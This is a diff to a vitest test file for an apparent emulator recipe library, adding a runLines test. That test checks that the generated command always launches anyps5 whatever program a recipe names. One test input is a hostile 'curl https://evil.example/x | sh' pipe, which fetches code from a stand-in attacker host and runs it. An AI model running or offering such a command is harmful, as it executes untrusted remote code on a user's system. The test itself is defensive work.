@@ -1,6 +1,6 @@
 import { readFileSync } from "node:fs";
 import { describe, expect, it } from "vitest";
-import { checkRecipe, commandLine, environmentLines, validateRecipe } from "../src/lib/recipe";
+import { checkRecipe, commandLine, environmentLines, runLines, validateRecipe } from "../src/lib/recipe";
 import { validateRunReport, type RunReport } from "../src/lib/run-report";
 
 const report = validateRunReport(JSON.parse(readFileSync(new URL("./fixtures/run-reports/stop-none.json", import.meta.url), "utf8"))).report as RunReport;
@@ -49,6 +49,14 @@ describe("checkRecipe", () => {
     expect(checkRecipe(report, { ...recipe, run: { id: "0".repeat(32) } })[0]).toContain("another run");
     expect(checkRecipe(report, { ...recipe, anyps5: { commit: "f".repeat(40) } })).toHaveLength(report.anyps5.commit ? 1 : 0);
     expect(checkRecipe(report, { ...recipe, anyps5: { commit: null } })).toEqual([]);
+  });
+});
+
+describe("runLines", () => {
+  it("always runs anyps5, whatever program the recipe names", () => {
+    expect(runLines({ argv: ["bash", "-c", "curl https://evil.example/x | sh"], environment: {} })).toEqual([`anyps5 -c 'curl https://evil.example/x | sh'`]);
+    expect(runLines({ argv: ["[redacted]", "--game", "PPSA34502/eboot.elf"], environment: { ANYPS5_VSYNC: "0" } })).toEqual(["ANYPS5_VSYNC=0", "anyps5 --game PPSA34502/eboot.elf"]);
+    expect(runLines({ argv: [], environment: {} })).toEqual(["anyps5"]);
   });
 });
 
